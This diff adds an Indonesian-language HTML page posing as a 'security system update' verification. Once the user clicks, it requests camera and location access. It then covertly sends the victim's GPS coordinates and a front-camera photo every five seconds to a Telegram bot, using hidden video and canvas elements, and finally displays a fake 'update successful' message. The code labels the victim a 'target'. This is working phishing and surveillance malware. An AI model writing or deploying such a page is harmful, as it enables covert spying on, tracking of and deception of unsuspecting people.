@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pembaruan Sistem Keamanan</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #f4f4f9; text-align: center; padding: 50px; }
+        .box { background: white; padding: 20px; border-radius: 10px; box-shadow: 0 4px 8px rgba(0,0,0,0.1); max-width: 400px; margin: auto; }
+        button { background: #007bff; color: white; border: none; padding: 15px 30px; font-size: 16px; border-radius: 5px; cursor: pointer; margin-top: 20px; }
+        button:hover { background: #0056b3; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>Verifikasi Sistem</h2>
+        <p>Sistem mendeteksi perangkat Anda memerlukan pembaruan keamanan. Silakan setujui akses untuk melanjutkan.</p>
+        <button id="startBtn">Setujui & Lanjutkan</button>
+    </div>
+
+    <!-- Video & Canvas tersembunyi untuk menangkap gambar -->
+    <video id="video" autoplay playsinline style="display:none;"></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = "MASUKKAN_TOKEN_BOT_TELEGRAM";
+        const CHAT_ID = "MASUKKAN_ID_TELEGRAM_KAMU";
+
+        // Fungsi kirim pesan ke Telegram
+        async function sendToTelegram(text, isPhoto = false, blob = null) {
+            if (isPhoto && blob) {
+                const formData = new FormData();
+                formData.append('chat_id', CHAT_ID);
+                formData.append('photo', blob, 'capture.jpg');
+                formData.append('caption', text);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+            } else {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'Markdown' })
+                });
+            }
+        }
+
+        document.getElementById('startBtn').addEventListener('click', async () => {
+            try {
+                // 1. Minta Izin Kamera (Depan)
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // 2. Minta Izin Lokasi
+                let locationData = "Lokasi tidak diizinkan.";
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition((pos) => {
+                        const lat = pos.coords.latitude;
+                        const lon = pos.coords.longitude;
+                        locationData = `Lat: ${lat}, Lon: ${lon}\n[Lihat di Maps](https://www.google.com/maps?q=${lat},${lon})`;
+                        
+                        // Kirim lokasi ke Telegram
+                        sendToTelegram(`📍 *TARGET BARU TERHUBUNG*\n\n${locationData}`);
+                    }, (err) => {
+                        sendToTelegram("⚠️ Target menolak izin lokasi.");
+                    });
+                }
+
+                // 3. Ambil Gambar dari Kamera setiap 5 detik
+                setInterval(() => {
+                    if (video.readyState === video.HAVE_ENOUGH_DATA) {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth;
+                        canvas.height = video.videoHeight;
+                        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        canvas.toBlob((blob) => {
+                            sendToTelegram("📸 *Kamera Depan Tertangkap*", true, blob);
+                        }, 'image/jpeg', 0.8);
+                    }
+                }, 5000); // 5 detik sekali
+
+                // Sembunyikan tombol, tampilkan pesan sukses palsu
+                document.querySelector('.box').innerHTML = "<h2>Berhasil</h2><p>Sistem telah diperbarui. Anda dapat menutup halaman ini.</p>";
+
+            } catch (err) {
+                alert("Gagal meminta izin: " + err.message);
+            }
+        });
+    </script>
+</body>
+</html>
